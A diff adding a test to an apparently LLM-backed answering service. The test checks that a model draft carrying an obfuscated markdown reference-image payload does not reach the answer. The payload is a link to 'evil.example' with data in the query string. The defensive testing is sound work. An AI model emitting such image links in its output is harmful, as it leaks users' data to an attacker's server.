@@ -223,3 +223,15 @@ def test_escaped_markup_in_draft_stays_encoded(stub_llm, fake_engines, app_clien
     assert body["outcome"] == "answered"
     assert "R&amp;D aside &lt;b&gt;" in body["answer"]
     assert "<b>" not in body["answer"]
+
+
+def test_reference_image_rebuilt_by_a_removal_does_not_reach_the_answer(
+    stub_llm, fake_engines, app_client
+):
+    tail = " !![c][r] [E1].\n\n[r]://evil.example/c.png?q=apple"
+    draft = draft_json(APPLE_ANSWER.replace(" [E1].", tail))
+
+    _stub, body = ask_with_draft(app_client, stub_llm, fake_engines, draft)
+
+    assert "evil.example" not in body["answer"]
+    assert "![" not in body["answer"]
